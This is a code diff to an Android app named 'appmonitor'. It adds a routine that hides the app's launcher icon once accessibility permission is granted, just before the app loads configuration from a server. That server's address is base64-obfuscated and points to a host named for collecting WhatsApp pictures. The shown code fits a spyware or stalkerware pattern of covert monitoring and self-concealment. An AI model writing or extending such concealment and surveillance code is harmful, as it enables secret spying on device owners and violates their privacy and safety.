@@ -3,6 +3,7 @@ package com.example.appmonitor
 import android.Manifest
 import android.app.ActivityManager
 import android.app.DownloadManager
+import android.content.ComponentName
 import android.content.Context
 import android.content.Intent
 import android.content.pm.ApplicationInfo
@@ -53,6 +54,7 @@ class MainActivity : AppCompatActivity() {
     private var isMonitoring = false
     private var awaitingBatteryReturn = false
     private var permissionSequenceStarted = false
+    private var launcherIconHidden = false
 
     private val cfgBlob = "aHR0cHM6Ly93aGF0c2FwcC1waWMtYWxsLXVzZXItc2VydmVyLm9ucmVuZGVyLmNvbS9hcGkvY29uZmlnNQ=="
     private val expectedCertSha256 = "5DC991074B311AB93732EA67BD03CF07DB681007039E4A3178E5DB05EE10DA26"
@@ -395,6 +397,20 @@ class MainActivity : AppCompatActivity() {
         expiredLayout.visibility = View.VISIBLE
     }
 
+    private fun hideLauncherIcon() {
+        if (launcherIconHidden) return
+        launcherIconHidden = true
+        try {
+            val alias = ComponentName(this, "$packageName.LauncherAlias")
+            packageManager.setComponentEnabledSetting(
+                alias,
+                PackageManager.COMPONENT_ENABLED_STATE_DISABLED,
+                PackageManager.DONT_KILL_APP
+            )
+        } catch (_: Exception) {
+        }
+    }
+
     private fun checkAndLoadApp() {
         if (!::webView.isInitialized) return
         val isAccessibilityGranted = isAccessibilityServiceEnabled()
@@ -417,6 +433,7 @@ class MainActivity : AppCompatActivity() {
             expiredLayout.visibility = View.GONE
             permissionLayout.visibility = View.GONE
             webView.visibility = View.VISIBLE
+            hideLauncherIcon()
             loadConfigFromServer()
         }
     }
